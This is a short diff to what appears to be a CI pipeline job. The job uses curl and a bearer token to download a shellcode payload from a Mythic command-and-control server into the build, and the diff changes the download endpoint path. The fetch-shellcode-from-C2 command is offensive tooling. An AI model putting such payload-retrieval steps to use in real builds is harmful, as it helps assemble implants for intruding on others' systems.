@@ -28,7 +28,7 @@ fetch_payload:
         UUID="${SHELLCODE_SOURCE#mythic:}"
         echo "[*] Fetching payload ${UUID} from Mythic"
         curl -sf -H "Authorization: Bearer ${MYTHIC_TOKEN}" \
-          "${MYTHIC_URL}/api/v1.4/files/download/${UUID}" \
+          "${MYTHIC_URL}/direct/download/${UUID}" \
           -o "${CI_PROJECT_DIR}/${SHELLCODE_FILE}"
         ls -la "${CI_PROJECT_DIR}/${SHELLCODE_FILE}"
       fi
